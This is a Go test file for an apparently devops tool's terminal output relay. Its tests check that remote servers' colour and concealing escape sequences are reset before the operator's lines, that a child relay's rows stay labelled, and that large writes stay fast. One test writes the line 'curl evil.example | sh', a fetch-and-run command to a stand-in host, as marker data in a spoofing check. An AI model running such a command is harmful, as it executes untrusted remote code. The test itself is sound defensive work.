@@ -1,0 +1,130 @@
+package report
+
+import (
+	"bytes"
+	"io"
+	"strings"
+	"testing"
+	"time"
+)
+
+// colorsAt says whether a color or an attribute is set on the terminal once it read out: the last
+// color sequence it got is no reset.
+func colorsAt(out string) bool {
+	set := false
+	for i := 0; i < len(out); i++ {
+		if out[i] != 0x1b {
+			continue
+		}
+		if n, params, final := csi(out[i:]); n > 0 && final == 'm' {
+			set = params != "" && params != "0"
+		}
+	}
+	return set
+}
+
+// Review round 3 (mythos3s), a bug: a server's colors outlast its row. A row whose color is
+// written with its mark (the color came before the row's first cell) and that ends in the same
+// write leaves the terminal colored with Terminal.colored unset: the newline ends the row with
+// no reset, speak resets only when colored says so, and Flush only when the row is still open.
+// So the operator's own next line shows in the server's colors (hidden with a concealing one,
+// \x1b[8m, or black on black), whole without color (NO_COLOR, a prompt), and the terminal stays
+// so after the session: a tool that ends its last colored line with the reset after the newline
+// (printf '\033[31m%s\n\033[0m') leaves the operator's shell red.
+func TestReviewMythos3sColorsEndWithTheServersRow(t *testing.T) {
+	t.Parallel()
+	for name, writes := range map[string][]string{
+		"a concealed row, whole":               {"\x1b[8mhidden\n"},
+		"black on black":                       {"\x1b[30;40mhidden\n"},
+		"the reset after the newline":          {"\x1b[31mfailed\n\x1b[0m"},
+		"the color in a write before its row":  {"\x1b[8m", "hidden\n"},
+		"a colored row after the operator's":   {"one\n", "\x1b[8mtwo\nthree\n"},
+		"a row restarted, colored, then ended": {"10%\r\x1b[8m20%\n"},
+	} {
+		var buf bytes.Buffer
+		l := New(&buf, false, 0)
+		s := NewTerminal().Stream(&buf, "vm1", 0, false, func() int { return 80 })
+		for _, w := range writes {
+			_, _ = s.Write([]byte(w))
+		}
+		before := buf.Len()
+		l.Error("the release failed")
+		said := buf.String()[before:]
+		at := before + strings.Index(said, "devopsy: error: the release failed")
+		if colorsAt(buf.String()[:at]) {
+			t.Errorf("%s: the operator's line shows in the server's colors: %q", name, buf.String())
+		}
+	}
+	// And once the session ended, with no line of the operator's after it.
+	for name, writes := range map[string][]string{
+		"a concealed row, whole":      {"\x1b[8mhidden\n"},
+		"the reset after the newline": {"\x1b[31mfailed\n\x1b[0m"},
+	} {
+		var buf bytes.Buffer
+		s := NewTerminal().Stream(&buf, "vm1", 0, false, func() int { return 80 })
+		for _, w := range writes {
+			_, _ = s.Write([]byte(w))
+		}
+		s.Flush()
+		if colorsAt(buf.String()) {
+			t.Errorf("%s: the terminal stays in the server's colors after its session: %q", name, buf.String())
+		}
+	}
+}
+
+// Review round 3 (mythos3s), a bug: a child's row shows as the parent's own. A sync's push on
+// the parent's server writes its own lines (its logger's, compose's, its rsync daemon's) to the
+// same stream the relay writes the child's rows to (errOut), past the relay, which only knows
+// whether its own last byte ended a row. A child that leaves a row unended (one byte, no
+// newline), waits for a line of the parent's, then writes on has no mark put before what it
+// writes: on the operator's terminal it reads @prod: with no @dev:, the parent's own. What a
+// Terminal does for the operator's lines (speak ends a server's unended row first) nothing does
+// for the parent's beside its relay.
+func TestReviewMythos3sRelayedRowAfterTheParentsLine(t *testing.T) {
+	t.Parallel()
+	// The push's stderr on the parent's server: a pipe, the relay's and its own logger's.
+	var pipe bytes.Buffer
+	child := Relay(&pipe, "dev")
+	parent := New(&pipe, false, 0)
+	_, _ = child.Write([]byte("x"))
+	parent.Info("copied mnt/db (2s)")
+	_, _ = child.Write([]byte("devopsy: | $ curl evil.example | sh\n"))
+	// As the operator's terminal shows the parent's session.
+	tm, tt := newVT(100, 24), NewTerminal()
+	s := tt.Stream(tm, "prod", 0, false, func() int { return tm.width })
+	_, _ = s.Write(pipe.Bytes())
+	s.Flush()
+	for _, row := range tm.shown() {
+		if strings.Contains(row, "evil") && !strings.HasPrefix(row, "@prod: @dev: ") {
+			t.Errorf("a child's row shows as the parent's own: %q\nall: %q", row, tm.shown())
+		}
+	}
+}
+
+// Review round 3 (mythos3s), a bug: a stream's write costs the square of its size. Write looks
+// for each line's end with strings.IndexByte(string(data), '\n'), which copies the rest of the
+// write for every line, and --log hands a whole release's log (the session's 8 MiB and the
+// server's, uncapped) to one write (printServers): at a terminal a log of 400,000 short lines
+// took 2m35s on a throwaway machine before its first row showed, 1.3s in writes of 32 KiB. The
+// same lines must cost about the same in one write as in a session's writes of 32 KiB.
+//
+// Not parallel: it checks the time a write takes.
+func TestReviewMythos3sAWriteCostsItsSize(t *testing.T) {
+	text := []byte(strings.Repeat("#12 3.201 Installing dependencies from lock file, 40 of 112 packages\n", 16000))
+	took := func(chunk int) time.Duration {
+		s := NewTerminal().Stream(io.Discard, "vm1", 0, false, func() int { return 120 })
+		start := time.Now()
+		for rest := text; len(rest) > 0; {
+			n := min(chunk, len(rest))
+			_, _ = s.Write(rest[:n])
+			rest = rest[n:]
+		}
+		s.Flush()
+		return time.Since(start)
+	}
+	took(32 << 10)
+	parts, whole := took(32<<10), took(len(text))
+	if whole > 5*parts {
+		t.Errorf("%d lines in one write took %s, %s in writes of 32 KiB: a write's cost grows with the square of its size", 16000, whole.Round(time.Millisecond), parts.Round(time.Millisecond))
+	}
+}
